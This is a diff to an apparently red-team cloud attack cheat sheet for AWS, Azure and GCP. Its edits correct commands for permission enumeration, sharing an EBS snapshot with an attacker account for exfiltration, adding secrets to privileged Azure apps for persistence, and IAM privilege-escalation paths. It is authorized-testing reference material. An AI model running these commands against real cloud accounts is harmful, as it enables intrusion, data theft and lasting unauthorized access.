@@ -35,7 +35,10 @@ These techniques are for authorized testing only. Before acting on any step agai
 aws sts get-caller-identity
 aws iam list-attached-user-policies --user-name $(aws sts get-caller-identity --query Arn --output text | awk -F/ '{print $NF}')
 aws iam list-attached-role-policies --role-name <role>
-aws iam simulate-principal-policy --policy-source-arn $(aws sts get-caller-identity --query Arn --output text) \
+# simulate-principal-policy rejects an assumed-role (sts) ARN: convert it to the IAM role ARN
+# (roles with a path need the path added back)
+ARN=$(aws sts get-caller-identity --query Arn --output text | sed -E 's#:sts::([0-9]+):assumed-role/([^/]+)/.*#:iam::\1:role/\2#')
+aws iam simulate-principal-policy --policy-source-arn "$ARN" \
   --action-names "*"
 ```
 
@@ -97,7 +100,7 @@ aws s3api list-buckets
 aws s3 ls s3://<bucket> --recursive | head
 aws s3api get-bucket-policy --bucket <bucket>
 
-# Cross-region snapshot share (data exfil without S3)
+# Cross-account snapshot share (data exfil without S3)
 aws ec2 modify-snapshot-attribute --snapshot-id snap-... \
   --attribute createVolumePermission \
   --create-volume-permission "Add=[{UserId=ATTACKER_ACCT}]"
@@ -196,8 +199,9 @@ az sql server ad-admin create -g RG -s server -u attacker@tenant -i <obj-id>
 ### Persistence
 
 ```bash
-# Add cert to existing privileged AAD application
+# Add a new client secret (password) to an existing privileged app without removing others
 az ad app credential reset --id <app-id> --append
+# (for a certificate instead: add --create-cert, or --cert @cert.pem)
 
 # Conditional Access bypass: add own service principal to "trusted locations" / exclusions
 # Custom rules to AAD Audit log retention
@@ -237,7 +241,7 @@ curl -H "Metadata-Flavor: Google" \
 | `iam.serviceAccountUser` + `compute.instances.create` | Pass SA to new VM | Run as SA via IMDS |
 | `iam.serviceAccountKeyAdmin` | Create JSON key for any SA | Persistent SA creds |
 | `cloudbuild.builds.create` | Build runs as Cloud Build SA (often Editor) | Editor on project |
-| `deploymentmanager.deployments.create` | Runs as DM SA (often Owner) | Owner |
+| `deploymentmanager.deployments.create` | Runs as the Google APIs service agent (`PROJECT_NUMBER@cloudservices.gserviceaccount.com`), which holds Editor | Editor |
 | `cloudfunctions.functions.create` + actAs | Pass any SA to function | Run as that SA |
 | `dataflow.jobs.create` + actAs | Same pattern | SA's perms |
 | `iam.roles.update` (custom roles) | Add permissions to a role you have | Self-elevate |
@@ -245,8 +249,8 @@ curl -H "Metadata-Flavor: Google" \
 
 ```bash
 # gcp_enum / gcp_scanner
-git clone https://github.com/google/gcp_scanner
-python gcp_scanner.py -k gcp.json -o out/
+pip install gcp-scanner
+python3 -m gcp_scanner -k <dir-with-key-files> -o out/
 
 # Hunt for SA impersonation paths
 gcloud iam service-accounts get-iam-policy <sa-email>
@@ -325,7 +329,7 @@ ECR/ACR/Artifact Registry — if you have push perms on a tag in use by producti
 | BloodHound + AzureHound |   | ✓ |   | Graph-based escalation |
 | ROADtools |   | ✓ |   | AAD recon + offline analysis |
 | MicroBurst |   | ✓ |   | PS-based offensive |
-| Stormspotter |   | ✓ |   | MS' own offensive enum |
+| CloudFox | ✓ | ✓ | ✓ | Attack-path situational awareness |
 | gcp_scanner |   |   | ✓ | Token-based recon |
 | GCPBucketBrute |   |   | ✓ | GCS bucket discovery |
 
